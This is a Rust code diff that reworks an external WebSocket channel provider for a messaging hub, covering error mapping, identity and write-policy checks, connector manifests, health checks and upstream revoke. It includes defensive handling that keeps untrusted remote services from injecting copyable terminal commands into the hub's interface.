+        | ChannelErrorCode::AttachmentInvalid
+        | ChannelErrorCode::UnsupportedContent
+        | ChannelErrorCode::IdempotencyConflict
+        | ChannelErrorCode::PermissionDenied
+        | ChannelErrorCode::CallbackDeadlineMissed => ProviderError::Rejected(steve_i18n::t!(
+            "channels.ext_ws.refused",
+            detail = err.to_string()
+        )),
+        ChannelErrorCode::RateLimited
+        | ChannelErrorCode::UpstreamUnavailable
+        | ChannelErrorCode::NetworkTimeout
+        | ChannelErrorCode::CursorUnknown
+        | ChannelErrorCode::CursorTooOld
+        | ChannelErrorCode::NotReady
+        | ChannelErrorCode::InternalError => ProviderError::Transient(steve_i18n::t!(
+            "channels.ext_ws.unavailable",
+            detail = err.to_string()
+        )),
     }
 }
 
-/// Writes may go out: not read-only, the remote session usable (§3.6, §9.2).
-fn writable(s: &Session) -> Result<(), ProviderError> {
-    let st = s.status();
-    if st.write_policy == WritePolicy::Forbidden {
+/// Write-specific translation: `PermissionDenied` on a write blocks further connection writes
+/// until re-enabled, matching Hub's write-block contract.
+fn map_write_err(err: ChannelError) -> ProviderError {
+    if err.code == ChannelErrorCode::PermissionDenied {
+        return ProviderError::Blocked(
+            BlockScope::Connection,
+            format!(
+                "{} [ext_ws forbidden (-32009)]",
+                steve_i18n::t!("channels.ext_ws.refused", detail = err.to_string())
+            ),
+        );
+    }
+    map_channel_err(err)
+}
+
+fn check_writable(hello: &ChannelHello) -> Result<(), ProviderError> {
+    if hello.write_policy == WritePolicy::Forbidden {
         return Err(ProviderError::Blocked(
             BlockScope::Connection,
             format!(
@@ -595,67 +488,30 @@ fn writable(s: &Session) -> Result<(), ProviderError> {
             ),
         ));
     }
-    match st.status {
-        SessionStatus::Ok => Ok(()),
-        SessionStatus::Expired => Err(ProviderError::Rejected(steve_i18n::t!(
-            "channels.ext_ws.session_expired"
+    match hello.auth_state {
+        AuthState::Ready => Ok(()),
+        AuthState::AuthRequired => Err(ProviderError::Auth(steve_i18n::t!(
+            "channels.ext_ws.unauthorized"
         ))),
-        SessionStatus::Locked => Err(ProviderError::Rejected(steve_i18n::t!(
+        AuthState::Locked => Err(ProviderError::Rejected(steve_i18n::t!(
             "channels.ext_ws.session_locked"
         ))),
+        AuthState::Degraded => Err(ProviderError::Rejected(steve_i18n::t!(
+            "channels.ext_ws.session_expired"
+        ))),
     }
 }
 
-/// `me.get`, checked (§4.1).
-pub(crate) async fn me(s: &Session) -> Result<Me, CallError> {
-    let v = ExtWs::read(s, "me.get", json!({}), s.timing().call).await?;
-    let bad = |m: &str| CallError::Rpc(wire::RpcError::new(Reason::Invalid, m));
-    let realm = v
-        .get("realm")
-        .and_then(Value::as_str)
-        .unwrap_or(&s.hello().realm)
-        .to_string();
-    if realm != s.hello().realm {
-        return Err(bad("me.get names another realm than hello"));
-    }
-    let user = v.get("user").ok_or_else(|| bad("me.get without a user"))?;
-    let primary = Handle::parse(user.get("id").unwrap_or(&Value::Null)).map_err(|e| bad(&e))?;
-    if primary.kind == HandleKind::Platform {
-        return Err(bad("a platform handle is never a primary handle"));
-    }
-    let identity = Identity::parse(v.get("identity")).map_err(|e| bad(&e))?;
-    if identity != s.hello().identity {
-        return Err(bad("me.get identity differs from hello"));
-    }
-    let display = wire::text_field(user, "display", 256);
-    Ok(Me {
-        identity,
-        realm,
-        named: display.is_some(),
-        display: display.unwrap_or_else(|| primary.value.clone()),
-        aliases: wire::aliases(user),
-        primary,
-    })
-}
-
-/// The connection's account handle for `me` (in [`SYSTEM`]).
-fn account_handle(me: &Me) -> String {
-    format!(
-        "{}:{}:{}",
-        me.realm,
-        me.primary.kind.name(),
-        me.primary.value
-    )
-}
-
-/// The identity is the one the connection was made with (§4.1, §5.7): else `account_changed`.
-pub(crate) fn same_identity(config: &Value, me: &Me) -> Result<(), ProviderError> {
-    let realm = config.get(REALM).and_then(Value::as_str);
-    let stored = config.get(ME).and_then(|m| Handle::parse(m).ok());
-    let identity = Identity::parse(config.get("identity")).ok();
-    let same = identity == Some(me.identity)
-        && realm.is_none_or(|r| r == me.realm)
-        && stored.is_none_or(|h| h == me.primary);
+/// Checks that the live `ChannelHello` still belongs to the same realm, identity mode, and
+/// `self_principal.id` recorded in `connections.config` at connect time.
+pub(crate) fn same_identity(config: &Value, hello: &ChannelHello) -> Result<(), ProviderError> {
+    let expected_identity = Identity::parse(config.get("identity")).ok();
+    let expected_realm = config.get(REALM).and_then(Value::as_str);
+    let expected_me = config.get(ME).and_then(Value::as_str);
+    let actual_identity = Identity::from_account_mode(hello.account_mode);
+    let same = expected_identity == Some(actual_identity)
+        && expected_realm.is_none_or(|r| r == hello.realm.as_str())
+        && expected_me.is_none_or(|m| m == hello.self_principal.id.as_str());
     if same {
         Ok(())
     } else {
@@ -665,225 +521,164 @@ pub(crate) fn same_identity(config: &Value, me: &Me) -> Result<(), ProviderError
     }
 }
 
-/// `expected_sender` of every write (§4.4): the primary handle `me.get` gave at connect time.
-fn expected_sender(cx: &ConnCx) -> Result<Value, ProviderError> {
-    cx.config()
-        .get(ME)
-        .and_then(|m| Handle::parse(m).ok())
-        .map(|h| h.to_value())
-        .ok_or_else(|| ProviderError::Auth(steve_i18n::t!("channels.ext_ws.account_changed")))
+pub(crate) fn account_handle(hello: &ChannelHello) -> String {
+    format!(
+        "{}:id:{}",
+        hello.realm.as_str(),
+        hello.self_principal.id.as_str()
+    )
 }
 
-/// `{source_id?, id?}` of a stored message (§4.4).
-fn target(msg: &MessageRef) -> Result<Value, ProviderError> {
-    let mut t = json!({});
-    if let Some(s) = msg.source_id.as_deref().filter(|s| !s.is_empty()) {
-        t["source_id"] = s.into();
+fn strip_realm_principal(realm: &str, handle: &str) -> Option<PrincipalId> {
+    let prefix = format!("{realm}:id:");
+    if let Some(id) = handle.strip_prefix(&prefix) {
+        return (!id.is_empty()).then(|| PrincipalId::from(id));
     }
-    if let Some(i) = msg.id() {
-        t["id"] = i.into();
+    // Accept bare principal ids only when they carry no realm prefix.
+    if !handle.is_empty() && !handle.contains(':') {
+        return Some(PrincipalId::from(handle));
     }
-    if t.as_object().is_some_and(|o| o.is_empty()) {
-        return Err(ProviderError::Rejected(steve_i18n::t!(
-            "channels.ext_ws.no_target"
-        )));
-    }
-    Ok(t)
+    None
 }
 
-/// The handle systems the Hub knows in workspace `ws` (a `platform` alias of another system is
-/// dropped, §6).
-pub(crate) fn known_systems(cx: &ConnCx) -> HashSet<String> {
-    cx.connections()
-        .modules()
-        .store
-        .read(|r| steve_store::Systems(r).list(cx.ws()))
-        .map(|v| v.into_iter().map(|s| s.id).collect())
-        .unwrap_or_default()
+/// Whether `hello` advertises IM messaging (not solely non-IM connector profiles).
+pub(crate) fn hello_has_messaging(hello: &ChannelHello) -> bool {
+    let has_non_im_profile = hello.profiles.iter().any(|p| p.id != CHANNEL_PROFILE_ID);
+    if !has_non_im_profile {
+        return true;
+    }
+    let c = &hello.capabilities;
+    c.history.is_usable()
+        || c.rich_text.is_usable()
+        || c.attachments.is_usable()
+        || c.threads.is_usable()
+        || c.reply_quote.is_usable()
+        || c.cards.is_usable()
+        || c.editing.is_usable()
+        || c.deletion.is_usable()
+        || c.reactions.is_usable()
+        || c.live_turn.is_usable()
 }
 
-/// One handle in the Hub (`None`: a platform handle of a system the Hub does not know).
-fn hub_ref(h: &Handle, realm: &str, known: &HashSet<String>) -> Option<HandleRef> {
-    let (system, handle) = h.hub(realm);
-    if h.kind == HandleKind::Platform && !known.contains(&system) {
-        return None;
-    }
-    Some(HandleRef::new(system, handle))
-}
-
-pub(crate) fn sender(s: &WireSender, realm: &str, known: &HashSet<String>) -> Sender {
-    let primary = hub_ref(&s.id, realm, known).unwrap_or_else(|| {
-        let (sys, h) = s.id.hub(realm);
-        HandleRef::new(sys, h)
-    });
-    let mut out = Sender::new(primary).bot(s.is_bot).external(s.external);
-    if let Some(d) = &s.display {
-        out = out.display_name(d.clone());
-    }
-    for a in &s.aliases {
-        if let Some(h) = hub_ref(a, realm, known) {
-            out = out.alias(h);
-        }
+fn sanitize_manifest_id(raw: &str) -> String {
+    let mut out: String = raw
+        .chars()
+        .map(|c| {
+            if c.is_ascii_alphanumeric() || matches!(c, '_' | '-') {
+                c
+            } else {
+                '_'
+            }
+        })
+        .take(64)
+        .collect();
+    if out.is_empty() {
+        out.push_str("channel_v2");
     }
     out
 }
 
-/// A wire message as the Hub takes it in (§6). `via`: `ws` or `history`.
-pub(crate) fn inbound(
-    m: &WireMessage,
-    realm: &str,
-    known: &HashSet<String>,
-    via: &str,
-) -> InboundMessage {
-    let mut msg = InboundMessage::without_id(
-        m.chat_id.clone(),
-        sender(&m.sender, realm, known),
-        m.text.clone(),
-        m.created_ms,
-    )
-    .source_id(m.source_id.clone())
-    .mine(m.is_mine);
-    msg.external_id = m.id.clone().unwrap_or_default();
-    msg.event_id = Some(m.source_id.clone());
-    msg.space_kind = m.chat_kind;
-    msg.space_name = m.chat_name.clone();
-    msg.thread_key = m.thread_id.clone();
-    msg.reply_to = m.reply_to.clone();
-    msg.root_id = m.root_id.clone();
-    msg.mentions = m
-        .mentions
-        .iter()
-        .map(|x| Mention {
-            handle: x.user.as_ref().and_then(|u| hub_ref(u, realm, known)),
-            name: x.name.clone(),
-            is_connection: x.is_me,
-        })
-        .collect();
-    msg.attachments = m.attachments.clone();
-    msg.via = Some(via.into());
-    msg.raw = m.raw.clone();
-    msg.edited = m.edited_ms;
-    if let Some((text, card)) = body_from_raw(&m.text, &m.raw) {
-        msg.text = text;
-        msg.attachments.extend(card);
-    }
-    msg
+fn key_ok(s: &str) -> bool {
+    !s.is_empty()
+        && s.len() <= 64
+        && s.bytes()
+            .all(|c| c.is_ascii_alphanumeric() || b"._-".contains(&c))
 }
 
-/// A text the remote could not render (empty, or a bracketed placeholder such as
-/// `[unsupported message]`) read again from `raw` via registered platform syntax hooks (§6):
-/// rich text and cards keep their words. Only a card's read-only `card` attachment comes along:
-/// media keys in `raw` are the platform's, not this protocol's (§8).
-fn body_from_raw(text: &str, raw: &Value) -> Option<(String, Vec<Value>)> {
-    let t = text.trim();
-    let placeholder = t.is_empty()
-        || (t.starts_with('[') && t.ends_with(']') && t.chars().count() <= 40 && !t.contains('\n'));
-    if !placeholder {
-        return None;
-    }
-    let (body, atts) = crate::syntax::reparse_raw(raw)?;
-    if body.trim().is_empty() {
-        return None;
-    }
-    Some((
-        body,
-        atts.into_iter().filter(|a| a["type"] == "card").collect(),
-    ))
-}
-
-/// One page of `messages.history` (§4.3): checked messages, the next page token, whether the
-/// remote saw the whole range. A malformed message is dropped and logged.
-pub(crate) async fn history_page(
-    s: &Session,
-    chat: &str,
-    from_ms: i64,
-    to_ms: i64,
-    limit: usize,
-    page: Option<&str>,
-    now: i64,
-) -> Result<(Vec<WireMessage>, Option<String>, bool), CallError> {
-    let mut params = json!({"chat_id": chat, "from_ms": from_ms, "to_ms": to_ms,
-        "limit": limit.clamp(1, s.limits().history_max_limit), "order": "asc"});
-    if let Some(p) = page {
-        params["page_token"] = p.into();
-    }
-    let v = ExtWs::read(s, "messages.history", params, s.timing().history).await?;
-    let max_text = s.limits().max_text_bytes;
-    let msgs = v
-        .get("messages")
-        .and_then(Value::as_array)
-        .map(|a| {
-            a.iter()
-                .filter_map(|m| match WireMessage::parse(m, now, max_text) {
-                    Ok(m)
-                        if m.chat_id == chat && m.created_ms >= from_ms && m.created_ms < to_ms =>
-                    {
-                        Some(m)
-                    }
-                    Ok(_) => None,
-                    Err(e) => {
-                        tracing::warn!("ext_ws: a history message dropped: {e}");
-                        None
-                    }
-                })
-                .collect()
-        })
-        .unwrap_or_default();
-    let next = v
-        .get("next_page_token")
-        .and_then(Value::as_str)
-        .filter(|t| wire::opaque_ok(t, 1024))
-        .map(str::to_string);
-    let complete = v.get("complete").and_then(Value::as_bool).unwrap_or(true);
-    Ok((msgs, next, complete))
-}
-
-/// Reads `[from_ms, to_ms)` of `chat`, oldest first: at most `max` messages and `pages` pages,
-/// each range at most 31 days. `bool`: everything in the range was read.
-#[allow(clippy::too_many_arguments)]
-pub(crate) async fn read_range(
-    s: &Session,
-    chat: &str,
-    from_ms: i64,
-    to_ms: i64,
-    max: usize,
-    page_limit: usize,
-    pages: usize,
-    now: i64,
-) -> Result<(Vec<WireMessage>, bool), CallError> {
-    let mut out: Vec<WireMessage> = Vec::new();
-    let mut complete = true;
-    let mut start = from_ms;
-    let mut used = 0;
-    while start < to_ms {
-        let end = (start + wire::MAX_HISTORY_RANGE_MS).min(to_ms);
-        let mut token: Option<String> = None;
-        loop {
-            if used >= pages || out.len() >= max {
-                return Ok((out, false));
+fn non_im_profiles(hello: &ChannelHello) -> Vec<crate::connector::Profile> {
+    let mut out = Vec::new();
+    for decl in &hello.profiles {
+        if decl.id == CHANNEL_PROFILE_ID || decl.id == WORKSPACE_OPS_PROFILE || !key_ok(&decl.id) {
+            continue;
+        }
+        let mut caps = Vec::new();
+        let mut features = Vec::new();
+        for item in &decl.capabilities {
+            if !key_ok(item) {
+                continue;
             }
-            used += 1;
-            let want = page_limit.min(max - out.len());
-            let (msgs, next, whole) =
-                history_page(s, chat, start, end, want, token.as_deref(), now).await?;
-            complete &= whole;
-            out.extend(msgs);
-            match next {
-                Some(t) if Some(&t) != token.as_ref() => token = Some(t),
-                _ => break,
+            if steve_modules::accounts::connections::CAPS.contains(&item.as_str())
+                || area_of(item).is_some()
+            {
+                if !caps.contains(item) {
+                    caps.push(item.clone());
+                }
+            } else if !features.contains(item) {
+                features.push(item.clone());
             }
         }
-        start = end;
+        if decl.id == "calendar.v1" && caps.is_empty() && decl.capabilities.is_empty() {
+            caps.push("cal.read".to_owned());
+        }
+        out.push(crate::connector::Profile {
+            id: decl.id.clone(),
+            caps,
+            features,
+        });
     }
-    Ok((out, complete))
+    out
 }
 
-/// Whether a service's hello advertises all required messaging features (`REQUIRED_FEATURES`).
-/// Connector-only plugins only need `["me", "changes"]` and return `false`.
-pub(crate) fn hello_has_messaging(hello: &wire::Hello) -> bool {
-    wire::REQUIRED_FEATURES
-        .iter()
-        .all(|f| hello.features.contains(*f))
+/// Builds a validated [`crate::connector::Manifest`] from `hello.profiles` (and `ops.manifest`
+/// when `workspace_ops.v1` is advertised). Returns `Ok(None)` for pure messaging plugins.
+pub(crate) async fn fetch_connector_manifest(
+    driver: &WireChannelDriver,
+    hello: &ChannelHello,
+) -> Result<Option<crate::connector::Manifest>, String> {
+    let mut profiles = non_im_profiles(hello);
+    let mut operations = Vec::new();
+    let mut events = Vec::new();
+    let mut id = sanitize_manifest_id(hello.plugin_id.as_str());
+
+    let has_workspace_ops = hello.profiles.iter().any(|p| p.id == WORKSPACE_OPS_PROFILE);
+    if has_workspace_ops {
+        let req = ProfileCallReq {
+            profile: WORKSPACE_OPS_PROFILE.to_owned(),
+            method: "ops.manifest".to_owned(),
+            arguments: RawJson::from_str("{}").expect("valid static json"),
+        };
+        let res = driver
+            .profile_call(req)
+            .await
+            .map_err(|e| format!("workspace_ops.v1 ops.manifest failed: {e}"))?;
+        let val: Value = serde_json::to_value(&res.result)
+            .map_err(|e| format!("invalid ops.manifest JSON: {e}"))?;
+        if let Some(custom_id) = val
+            .get("id")
+            .and_then(Value::as_str)
+            .filter(|s| !s.is_empty())
+        {
+            id = sanitize_manifest_id(custom_id);
+        }
+        if let Some(ops) = val.get("operations").and_then(Value::as_array) {
+            operations = ops.clone();
+        }
+        if let Some(evs) = val.get("events").and_then(Value::as_array) {
+            events = evs.clone();
+        }
+        if let Some(extra_profs) = val.get("profiles").and_then(Value::as_array) {
+            for p in extra_profs {
+                if let Ok(parsed) = serde_json::from_value::<crate::connector::Profile>(p.clone())
+                    && !profiles.iter().any(|existing| existing.id == parsed.id)
+                {
+                    profiles.push(parsed);
+                }
+            }
+        }
+    }
+
+    if profiles.is_empty() && operations.is_empty() {
+        return Ok(None);
+    }
+
+    let raw = json!({
+        "version": 2,
+        "id": id,
+        "operations": operations,
+        "events": events,
+        "profiles": profiles,
+    });
+    crate::connector::Manifest::parse(&raw).map(Some)
 }
 
 fn resource_area(resource: &str) -> Option<&'static str> {
@@ -957,14 +752,73 @@ fn ext_ws_has_messaging(config: &Value, derived: &[CapSpec]) -> bool {
     }
 }
 
-impl ExtWs {
-    /// Runtime write capability code gating non-read-only connector operations
-    /// (mirrors `connector::connector_tools`).
-    fn write_gate_cap(&self) -> &'static str {
-        match self.identity {
-            Identity::Self_ => "msg.send_as_user",
-            Identity::Bot => "msg.send",
-        }
+fn message_locator(msg: &MessageRef) -> Result<MessageLocator, ProviderError> {
+    let source_id = msg
+        .source_id
+        .as_deref()
+        .filter(|s| !s.is_empty())
+        .map(MessageSourceId::from);
+    let platform_id = msg
+        .id()
+        .filter(|s| !s.is_empty())
+        .map(PlatformMessageId::from);
+    if source_id.is_none() && platform_id.is_none() {
+        return Err(ProviderError::Rejected(steve_i18n::t!(
+            "channels.ext_ws.no_target"
+        )));
+    }
+    Ok(MessageLocator {
+        space_id: RemoteSpaceId::from(msg.space_ext_id.as_str()),
+        source_id,
+        platform_id,
+    })
+}
+
+fn map_reaction_kind(kind: ReactionKind) -> SemanticReaction {
+    match kind {
+        ReactionKind::Ack => SemanticReaction::Ack,
+        ReactionKind::Done => SemanticReaction::Done,
+        ReactionKind::Failed => SemanticReaction::Failed,
+    }
+}
+
+fn is_forbidden_hint_char(c: char) -> bool {
+    c.is_control()
+        || matches!(
+            c,
+            '\u{061C}'
+                | '\u{200E}'..='\u{200F}'
+                | '\u{2028}'..='\u{202E}'
+                | '\u{2066}'..='\u{2069}'
+                | '\u{FEFF}'
+        )
+}
+
+fn clean_manual_hint(raw: &str) -> Option<String> {
+    let trimmed = raw.trim();
+    if trimmed.is_empty()
+        || trimmed.len() > MAX_MANUAL_HINT_BYTES
+        || trimmed.chars().any(is_forbidden_hint_char)
+    {
+        return None;
+    }
+    Some(trimmed.to_owned())
+}
+
+fn map_disconnect_revoke(res: &DisconnectRes, trusted_hint: Option<String>) -> UpstreamRevoke {
+    // SECURITY: NEVER surface `res.manual_command` from the wire as a copyable UI hint.
+    // Untrusted/compromised remote services must not inject terminal commands; only the
+    // Hub-trusted manifest `revoke_hint` (`trusted_hint`) is surfaced.
+    match res.revoke_status {
+        RevokeStatus::Revoked => UpstreamRevoke::revoked(),
+        RevokeStatus::Unsupported => UpstreamRevoke::unsupported(trusted_hint),
+        RevokeStatus::Skipped => UpstreamRevoke::skipped(trusted_hint),
+        RevokeStatus::Failed => UpstreamRevoke::failed(
+            trusted_hint,
+            res.reason_code
+                .as_deref()
+                .unwrap_or("upstream revoke failed"),
+        ),
     }
 }
 
@@ -1013,10 +867,6 @@ impl ConnectionProvider for ExtWs {
             .operations
             .iter()
             .any(|op| !op.read_only() && !(self.identity == Identity::Bot && op.as_you()));
-        // Every `ext_ws` connection speaks the `me` + `changes` protocol whose long-connection
-        // lifecycle (`ext_ws::decl().receive_cap`) is gated on `msg.receive`. Always retain
-        // `msg.receive` so connector-only services keep their `changes` feed live and callers
-        // can disable write capabilities via `PATCH {"caps": ["msg.receive"]}`.
         let mut out = if messaging {
             self.available_caps(granted_scopes)
         } else if has_write_op {
@@ -1154,8 +1004,6 @@ impl ConnectionProvider for ExtWs {
                             }
                         }
                     } else if cap.ends_with(".write") {
-                        // Runtime connector dispatch gates non-read-only operations on
-                        // `msg.send_as_user` (self) or `msg.send` (bot).
                         if write_allowed {
                             any_allowed = true;
                             if write_enabled {
@@ -1186,11 +1034,7 @@ impl ConnectionProvider for ExtWs {
             .collect()
     }
 
-    fn integration_detail(
-        &self,
-        config: &Value,
-        _caps: &[steve_modules::accounts::connections::CapState],
-    ) -> Option<Value> {
+    fn integration_detail(&self, config: &Value, _caps: &[CapState]) -> Option<Value> {
         Some(json!({"external_write_policy": {
             "policy": config.get(WRITE_POLICY),
             "observed_at": config.get(WRITE_POLICY_AT),
@@ -1201,88 +1045,135 @@ impl ConnectionProvider for ExtWs {
         format!("{account} 的渠道服务需要重新连接")
     }
 
-    /// The URL and pin, when the request carries them in `config` (the form's plain fields are
-    /// checked again by `verify`, and before every dial).
+    /// Validates user-supplied `POST /api/connections` configuration.
+    ///
+    /// Security invariant: HTTP callers MUST NEVER smuggle Hub-managed plugin fields
+    /// (`socket_path`, `plugin_id`, `revoke_hint`). Local Unix socket plugins connect strictly
+    /// through the in-process `steve-hub::plugins::connect` seam (`Connections::connect`).
     fn check_config(&self, _cx: &StartCx<'_>, config: &Value) -> Result<(), ProviderError> {
-        if let Some(url) = config.get(URL).and_then(Value::as_str) {
-            endpoint::check(url, config.get(PIN).and_then(Value::as_str))
-                .map_err(|e| ProviderError::Rejected(e.message()))?;
-        }
-        Ok(())
+        validate_user_config(config)
     }
 
-    /// The channel service vouches for who is signed in there; the connection is yours.
     fn claims_self(&self) -> bool {
         self.identity == Identity::Self_
     }
 
     async fn verify(&self, cx: &ConnCx) -> Result<AccountInfo, ProviderError> {
-        let (s, _notes, me) = self.open(cx).await.map_err(OpenFail::into_provider)?;
-        s.close(1000, "verified");
-        let known = known_systems(cx);
-        let has_messaging = hello_has_messaging(s.hello());
-        let mut info = AccountInfo::new(account_handle(&me), me.display.clone()).config(json!({
-            "identity": me.identity.name(),
-            REALM: me.realm,
-            ME: me.primary.to_value(),
-            "server": s.hello().server,
-            "connector": s.hello().connector,
+        let driver = self.open(cx).await.map_err(OpenFail::into_provider)?;
+        let hello = driver.handshake().clone();
+        let connector = fetch_connector_manifest(&driver, &hello)
+            .await
+            .map_err(ProviderError::Rejected)?;
+        driver.close();
+
+        let has_messaging = hello_has_messaging(&hello);
+        let display = hello
+            .self_principal
+            .display_name
+            .as_deref()
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .unwrap_or_else(|| hello.self_principal.id.as_str())
+            .to_owned();
+        let platform = {
+            let p = hello.platform_code.as_str().trim();
+            if p.is_empty() || p == SYSTEM {
+                Value::Null
+            } else {
+                Value::String(p.to_owned())
+            }
+        };
+        let mut info = AccountInfo::new(account_handle(&hello), display).config(json!({
+            "identity": self.identity.name(),
+            REALM: hello.realm.as_str(),
+            ME: hello.self_principal.id.as_str(),
+            "server": format!("{} {}", hello.plugin_id.as_str(), hello.plugin_version),
+            "connector": connector,
             CHANNEL_MESSAGING: has_messaging,
-            PLATFORM: s.hello().platform,
-            SUPPORTS_REVOKE: s.has(FEATURE_DISCONNECT),
-            WRITE_POLICY: s.status().write_policy.name(),
+            PLATFORM: platform,
+            SUPPORTS_REVOKE: true,
+            WRITE_POLICY: write_policy_name(hello.write_policy),
             WRITE_POLICY_AT: cx.connections().modules().clock.now(),
         }));
         info.strict_identity_owner = true;
         if self.identity == Identity::Bot {
             info = info.owner(Owner::Bot).kind("app_bot");
         }
-        if me.primary.kind == HandleKind::Email {
-            info = info.alias("mail", &me.primary.value.to_lowercase());
-        }
-        for a in &me.aliases {
-            if let Some(h) = hub_ref(a, &me.realm, &known) {
-                info = info.alias(&h.system, &h.handle);
+        for key in &hello.self_principal.cross_app_keys {
+            match key.kind {
+                IdentityKeyKind::Email => {
+                    info = info.alias("mail", &key.value.to_lowercase());
+                }
+                IdentityKeyKind::UnionId
+                | IdentityKeyKind::GlobalHandle
+                | IdentityKeyKind::TenantUserId => {
+                    info = info.alias(
+                        SYSTEM,
+                        &format!("{}:stable:{}", hello.realm.as_str(), key.value),
+                    );
+                }
             }
         }
         Ok(info)
     }
 
-    /// The feed's session when it runs (a session that is not usable is a failure, never a
-    /// re-authorization: the channel service brings it back); else a dial.
     async fn health(&self, cx: &ConnCx) -> Health {
-        if let Some(s) = self.live(cx.id()) {
-            Self::remember_write_policy(cx, &s).await;
-            return match s.status().status {
-                SessionStatus::Ok => Health::Ok,
-                SessionStatus::Expired => {
-                    Health::Failed(steve_i18n::t!("channels.ext_ws.session_expired"))
+        if let Some(live) = self.live(cx.id()) {
+            match live.driver.health().await {
+                Ok(h) => {
+                    Self::remember_write_policy(cx, h.write_policy).await;
+                    return match (h.auth_state, h.upstream_state) {
+                        (AuthState::AuthRequired, _) => {
+                            Health::Auth(steve_i18n::t!("channels.ext_ws.unauthorized"))
+                        }
+                        (AuthState::Locked, _) => {
+                            Health::Failed(steve_i18n::t!("channels.ext_ws.session_locked"))
+                        }
+                        (AuthState::Degraded, _) => {
+                            Health::Failed(steve_i18n::t!("channels.ext_ws.session_expired"))
+                        }
+                        (_, UpstreamState::Down) => Health::Failed(steve_i18n::t!(
+                            "channels.ext_ws.unavailable",
+                            detail = h.detail_code.unwrap_or_else(|| "upstream_down".into())
+                        )),
+                        (AuthState::Ready, UpstreamState::Ok | UpstreamState::Degraded) => {
+                            Health::Ok
+                        }
+                    };
                 }
-                SessionStatus::Locked => {
-                    Health::Failed(steve_i18n::t!("channels.ext_ws.session_locked"))
-                }
-            };
+                Err(e) => return Health::from(&map_channel_err(e)),
+            }
         }
         match self.open(cx).await {
-            Ok((s, _, me)) => {
-                s.close(1000, "health");
-                match same_identity(cx.config(), &me) {
+            Ok(driver) => {
+                let hello = driver.handshake().clone();
+                let res = match same_identity(cx.config(), &hello) {
                     Ok(()) => {
-                        Self::remember_write_policy(cx, &s).await;
-                        Health::Ok
+                        Self::remember_write_policy(cx, hello.write_policy).await;
+                        match hello.auth_state {
+                            AuthState::Ready => Health::Ok,
+                            AuthState::AuthRequired => {
+                                Health::Auth(steve_i18n::t!("channels.ext_ws.unauthorized"))
+                            }
+                            AuthState::Locked => {
+                                Health::Failed(steve_i18n::t!("channels.ext_ws.session_locked"))
+                            }
+                            AuthState::Degraded => {
+                                Health::Failed(steve_i18n::t!("channels.ext_ws.session_expired"))
+                            }
+                        }
                     }
                     Err(e) => Health::from(&e),
-                }
+                };
+                driver.close();
+                res
             }
             Err(e) => Health::from(&e.into_provider()),
         }
     }
 
-    fn upstream_credential_info(
-        &self,
-        config: &Value,
-    ) -> steve_modules::accounts::connections::UpstreamCredentialInfo {
-        steve_modules::accounts::connections::UpstreamCredentialInfo {
+    fn upstream_credential_info(&self, config: &Value) -> UpstreamCredentialInfo {
+        UpstreamCredentialInfo {
             supports_revoke: config
                 .get(SUPPORTS_REVOKE)
                 .and_then(Value::as_bool)
@@ -1294,44 +1185,34 @@ impl ConnectionProvider for ExtWs {
         }
     }
 
-    async fn revoke(
-        &self,
-        cx: &ConnCx,
-    ) -> Result<steve_modules::accounts::connections::UpstreamRevoke, ProviderError> {
-        use steve_modules::accounts::connections::UpstreamRevoke;
+    async fn revoke(&self, cx: &ConnCx) -> Result<UpstreamRevoke, ProviderError> {
         let info = self.upstream_credential_info(cx.config());
-        let fallback_hint = info.manual_hint.clone();
-        // Bound the entire revoke attempt (session establishment + outbound send + RPC reply)
-        // under one outer timeout so a stalled peer can never block local disconnect or Vault
-        // credential destruction.
+        let trusted_hint = info.manual_hint.clone();
         let outcome = tokio::time::timeout(REVOKE_TIMEOUT, async {
             let u = match self.session(cx).await {
                 Ok(u) => u,
                 Err(e) => {
                     return if info.supports_revoke {
-                        UpstreamRevoke::failed(fallback_hint.clone(), e.to_string())
+                        UpstreamRevoke::failed(trusted_hint.clone(), e.to_string())
                     } else {
-                        UpstreamRevoke::unsupported(fallback_hint.clone())
+                        UpstreamRevoke::unsupported(trusted_hint.clone())
                     };
                 }
             };
-            if !u.s.has(FEATURE_DISCONNECT) {
-                return UpstreamRevoke::unsupported(fallback_hint.clone());
-            }
             match u
-                .s
-                .call(
-                    FEATURE_DISCONNECT,
-                    json!({ "revoke_upstream": true }),
-                    REVOKE_TIMEOUT,
-                )
+                .driver
+                .disconnect(DisconnectReq {
+                    revoke_upstream: true,
+                })
                 .await
             {
-                Ok(v) => parse_disconnect_revoke(&v, fallback_hint.clone()),
-                Err(CallError::Rpc(ref rpc)) if rpc.reason == Reason::Unsupported => {
-                    UpstreamRevoke::unsupported(fallback_hint.clone())
+                Ok(res) => map_disconnect_revoke(&res, trusted_hint.clone()),
+                Err(e) if e.code == ChannelErrorCode::CapabilityUnsupported => {
+                    UpstreamRevoke::unsupported(trusted_hint.clone())
                 }
-                Err(e) => UpstreamRevoke::failed(fallback_hint.clone(), call_err(e).to_string()),
+                Err(e) => {
+                    UpstreamRevoke::failed(trusted_hint.clone(), map_channel_err(e).to_string())
+                }
             }
         })
         .await;
@@ -1346,51 +1227,6 @@ impl ConnectionProvider for ExtWs {
     }
 }
 
-fn is_forbidden_hint_char(c: char) -> bool {
-    c.is_control()
-        || matches!(
-            c,
-            '\u{061C}'
-                | '\u{200E}'..='\u{200F}'
-                | '\u{2028}'..='\u{202E}'
-                | '\u{2066}'..='\u{2069}'
-                | '\u{FEFF}'
-        )
-}
-
-fn clean_manual_hint(raw: &str) -> Option<String> {
-    let trimmed = raw.trim();
-    if trimmed.is_empty()
-        || trimmed.len() > MAX_MANUAL_HINT_BYTES
-        || trimmed.chars().any(is_forbidden_hint_char)
-    {
-        return None;
-    }
-    Some(trimmed.to_owned())
-}
-
-fn parse_disconnect_revoke(
-    v: &Value,
-    trusted_hint: Option<String>,
-) -> steve_modules::accounts::connections::UpstreamRevoke {
-    use steve_modules::accounts::connections::UpstreamRevoke;
-    // Never accept a remote `manual_hint` over the wire: remote `ext_ws` peers are untrusted
-    // and must not inject copyable terminal commands into the Hub UI. Only the Hub-recorded
-    // manifest `revoke_hint` (`trusted_hint`) is surfaced as a copyable hint.
-    let hint = trusted_hint;
-    match v.get("revoked").and_then(Value::as_str) {
-        Some("ok") | Some("revoked") => UpstreamRevoke::revoked(),
-        Some("unsupported") => UpstreamRevoke::unsupported(hint),
-        Some("failed") => UpstreamRevoke::failed(
-            hint,
-            v.get("error")
-                .and_then(Value::as_str)
-                .unwrap_or("upstream revoke failed"),
-        ),
-        _ => UpstreamRevoke::failed(hint, "invalid disconnect revoke response"),
-    }
-}
